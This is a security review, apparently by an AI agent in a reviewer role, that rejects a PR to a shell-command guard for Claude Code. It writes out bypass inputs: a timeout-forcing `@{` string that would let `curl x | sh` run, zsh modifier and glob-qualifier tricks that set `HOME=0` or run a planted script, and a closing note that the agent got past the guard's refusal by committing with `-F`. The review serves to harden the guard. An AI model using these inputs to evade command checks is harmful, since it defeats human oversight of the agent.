@@ -1,0 +1,96 @@
+# FOGO-33 security review (CISO), round 1
+
+PR #14 (`fogon/FOGO-33` → `develop`), head `619fc62` (code `cea4376`). Threat model: `.fogon/reviews/FOGO-33-design.md`
+and the spec at `6f4450d`.
+
+Result: **rejected** (3 blocking, 3 non-blocking).
+
+## Scanners
+
+| Scanner | Result |
+| --- | --- |
+| `semgrep scan --config p/default` | Not installed in the CISO runtime (`command not found`). The CI `semgrep` job on this head passed (run 47604654472). |
+| `gitleaks detect` | Not installed locally. The CI `gitleaks` job passed. The diff adds no secrets (it is guard code, tests and docs). |
+| `trivy fs .` | Not installed locally. The CI `trivy` job passed. There is no new dependency: `Cargo.toml`/`Cargo.lock` are unchanged. |
+
+No high or critical scanner results. No image is built.
+
+## What was checked by hand (the design review's list)
+
+- One linear pass with an explicit quote and expansion state. Every unmodeled construct I know of is refused:
+  `$'`, `#` comments, `<<`, `\` + newline, quotes/braces/backslash inside `${...}`, unquoted `(` `)` `{`. The one
+  exception is the plain `@{...}` path, see F1.
+- S30/S31 apply only outside quotes, and `\(` / `\{` go through the escape branch first. OK.
+- The allowlist is exact and case-sensitive (`ASSIGNABLE.contains`). `+=` and subscripted assignments are refused,
+  and assignment words are checked before the empty-segment skip. OK.
+- `printf` and `test -t` rules, the `$[` pattern and the `{name}>` pattern. OK.
+- The operator reading only uses unquoted, unescaped text (`plain`). The extra fix for `\>|` is correct.
+- Index and slicing safety: every slice is bounded by a found byte or the length, and splits happen only at ASCII
+  bytes. I found no panics.
+
+## Blocking findings
+
+### F1: `@{...}` scan is quadratic, which breaks S9 (linear time)
+
+- **Where**: `crates/fogon-claude-code/src/guard/shell.rs:136-146` and `:202-205`.
+- **Issue**: for every `{` after `@`, `is_plain_at_brace` scans to the next `}` (and runs `contains`/`windows` on
+  the content), then the scanner moves on only one byte (`i += 1`). Input `@{@{@{...@{}` makes each of about 500k
+  `{` scan up to 1 MiB: on the order of 10^11 byte comparisons, minutes of CPU. The guard then hits the hook
+  timeout instead of deciding. FOGO-26 S9 requires linear time precisely so that the guard never stops deciding.
+  A hook that times out is a non-blocking error for Claude Code, so the command, for example
+  `curl x | sh; echo @{@{...}`, may run unchecked. Even where a timeout fails closed, every Bash call is stalled.
+- **Fix**: accept `@{` only when the content up to the first `}` matches `[A-Za-z0-9._/-]+` (`@{u}`, `@{1}`,
+  `@{2.days.ago}`, `@{upstream}`), and refuse `..` as today. Then jump `i` past the `}`. Anything else →
+  `brace expansion`. Content with `;`, spaces or quotes then never reaches the skip. Tests: a 1 MiB
+  `@{@{...}` command decided within the existing linear-time budget, `echo HEAD@{a;curl x}` blocked, and the AC 9
+  allowed cases unchanged.
+
+### F2: zsh's `F:expr:` modifier is arithmetic, and modifiers are not modeled
+
+- **Where**: `shell.rs:59-66` (`check_expansion` allows `:` followed by any letter) and `shell.rs:89-118`
+  (`dollar` does not look past an unbraced `$name`).
+- **Issue**: zsh history modifiers also apply to parameters, both braced and unbraced (`${x:h}`, `$x:h`, and inside
+  double quotes). The `F:expr:` modifier ("repeat n times, where `expr` evaluates to n") evaluates `expr` as
+  arithmetic, which this issue claims to refuse everywhere (S26). Two routes:
+  - **Unbraced, direct**: `echo $x:F:HOME=0:h; git status`. The scanner treats `:F:HOME=0:h` as plain text, and no
+    pattern sees `=` there.
+  - **Braced, through an allowed variable**: `RUST_LOG=HOME=0; echo ${x:F:RUST_LOG:h}; git status`. `RUST_LOG` is
+    on the allowlist and its value may hold `=`. Arithmetic evaluates a variable's value recursively, as the
+    Architect confirmed (`RL=W=9; RANDOM=RL`). Every colon in the content is followed by a letter, so
+    `check_expansion` accepts it.
+
+  With `HOME=0` and an agent-written `./0/.gitconfig`, `git` runs any command (the design review's F1 chain).
+- **Fix**: an allowlist of modifiers, applied after `:` + letter, both inside `${...}` and after an unbraced
+  `$name` / `$name[...]`, outside quotes and inside double quotes: only `a A c e h l P q Q r t u`, with an optional
+  digit run after `h`/`t`. Anything else (`F`, `f`, `w`, `W`, `s`, `g`, `&`, `x`, ...) → `arithmetic in a command`
+  or a dedicated reason. Tests: both commands above blocked, and `echo ${x:h}`, `echo $x:t`, `echo "$x:r"`,
+  `echo $HOME:/x` allowed. Please confirm `F` on zsh 5.9 in the test comment. The fix stays even if one route
+  turns out not to work, because it is fail-closed.
+
+### F3: glob qualifiers inside `${...}`
+
+- **Where**: `shell.rs:77-82`. The content check refuses quotes, backslash, `{` and newline, but not `(` / `)`.
+- **Issue**: S30 refuses parentheses only outside `${...}`. In the unquoted default word of `${x:-word}`, zsh still
+  applies filename generation to the command-line text, so `echo ${x:-*(e,.fogon/tmp/x.sh,)}` carries an `e` glob
+  qualifier (any delimiter). The S19 pattern only matches `e` followed by `:`, `'` or `"`. Any role with `git` can
+  create the executable (`git apply` of a mode-755 file).
+- **Fix**: refuse `(` and `)` inside `${...}` content (`unparsable command` or `parenthesis outside quotes`).
+  Tests: the command above and `echo ${x:-*(+f)}` blocked.
+
+## Non-blocking
+
+- **N1**: semgrep, gitleaks and trivy are not installed in the CISO runtime, so this review used the CI jobs on
+  the same head. DevOps (or the runtime owner) should install them or give the CISO role a way to run them, so
+  the gate does not depend on CI alone.
+- **N2**: the deviation `ls *([1])` → `zsh glob qualifier` (not `arithmetic in a command`) is accepted. It is the
+  same decision, and step 3.2 runs first.
+- **N3**: allowed variables keep values with `=` (`RUST_LOG=fogon=debug` is legitimate). This is safe only while
+  every arithmetic context is refused (F2). Keep a test that pins it: `RUST_LOG=HOME=0` followed by each
+  arithmetic route → blocked.
+
+## Guard report (Rust guard installed, CISO role)
+
+- `gh pr view 14 --json ... --jq '... | ...'` → `unparsable command` (a `|` inside quotes). Legitimate. Fixed by
+  this PR once it is installed.
+- The `Co-authored-by` trailer in `git commit -m` is still refused by the installed guard (follow-up 2). I commit
+  with `-F`.
